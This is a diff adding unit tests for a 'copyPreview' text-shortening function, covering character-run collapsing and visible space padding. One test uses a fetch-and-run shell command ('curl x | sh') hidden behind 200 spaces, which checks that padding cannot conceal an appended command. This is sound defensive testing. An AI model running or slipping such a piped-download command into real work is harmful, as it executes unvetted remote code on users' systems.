@@ -168,8 +168,25 @@ describe('copyPreview', () => {
   })
 
   it('shortens long text and says how long it is', () => {
-    const long = 'x'.repeat(100)
-    expect(copyPreview(long, 10)).toBe('xxxxxxxxx… (100 characters)')
-    expect(copyPreview('🙂'.repeat(20), 10)).toBe('🙂'.repeat(9) + '… (20 characters)')
+    const long = 'abcdefghij'.repeat(10)
+    expect(copyPreview(long, 10)).toBe('abcdefghi… (100 characters)')
+    expect(copyPreview('🙂😀'.repeat(10), 10)).toBe('🙂😀'.repeat(4) + '🙂… (20 characters)')
+  })
+
+  it("shortens long runs of one character, such as a TUI's rule line", () => {
+    expect(copyPreview('work?"\n' + '─'.repeat(120))).toBe('work?"⏎─×120')
+    expect(copyPreview('a\n\n\n\n\n\n\n\n\n\nb')).toBe('a⏎×10b')
+    expect(copyPreview('-'.repeat(9))).toBe('-'.repeat(9))
+  })
+
+  it('shows space padding as a run, so it cannot push text past the cut', () => {
+    const hidden = 'echo hi' + ' '.repeat(200) + '; curl x | sh'
+    expect(copyPreview(hidden)).toBe('echo hi␣×200; curl x | sh')
+  })
+
+  it('cuts after a run without splitting its count', () => {
+    expect(copyPreview('abcdefgh' + '─'.repeat(50) + 'tail', 10)).toBe(
+      'abcdefgh─×50… (62 characters)'
+    )
   })
 })
